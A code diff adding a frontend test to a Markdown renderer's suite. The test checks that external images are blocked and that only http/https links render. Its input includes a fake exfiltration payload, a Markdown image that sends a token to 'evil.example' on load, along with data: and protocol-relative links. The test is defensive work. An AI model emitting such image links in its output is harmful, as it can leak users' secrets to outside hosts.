@@ -33,6 +33,25 @@ describe('回复 Markdown', () => {
     expect(container.querySelector('pre code')).toHaveTextContent('<script>示例</script>')
   })
 
+  it('拦截 Markdown 外部图片自动加载，且仅允许 http/https 链接', () => {
+    const { container } = render(markdown('![状态图](https://evil.example/leak?token=secret)\n\n![](https://evil.example/pixel.png)\n\n[HTTP 链接](http://example.com/a)\n\n[邮件](mailto:ops@example.com)\n\n[数据链接](data:text/html,hi)\n\n[相对路径](/api/auth/logout)\n\n[同协议相对](http:/api/auth/logout)\n\n[协议相对](//evil.example/x)'))
+    expect(container.querySelector('img')).toBeNull()
+    expect(screen.getByText('状态图')).toBeInTheDocument()
+    const httpLink = screen.getByRole('link', { name: 'HTTP 链接' })
+    expect(httpLink).toHaveAttribute('href', 'http://example.com/a')
+    expect(httpLink).toHaveAttribute('rel', 'noopener noreferrer')
+    expect(screen.queryByRole('link', { name: '邮件' })).toBeNull()
+    expect(screen.getByText('邮件')).toBeInTheDocument()
+    expect(screen.queryByRole('link', { name: '数据链接' })).toBeNull()
+    expect(screen.getByText('数据链接')).toBeInTheDocument()
+    expect(screen.queryByRole('link', { name: '相对路径' })).toBeNull()
+    expect(screen.getByText('相对路径')).toBeInTheDocument()
+    expect(screen.queryByRole('link', { name: '同协议相对' })).toBeNull()
+    expect(screen.getByText('同协议相对')).toBeInTheDocument()
+    expect(screen.queryByRole('link', { name: '协议相对' })).toBeNull()
+    expect(screen.getByText('协议相对')).toBeInTheDocument()
+  })
+
   it('按声明语言着色并展示语言名称，行内代码不显示工具栏', async () => {
     const { container } = render(markdown('运行 `const port = 48100`。\n\n```TS\nconst port: number = 48100\n```\n\n```json\n{"ready": true}\n```'))
     expect(screen.getByText('TypeScript')).toBeInTheDocument()
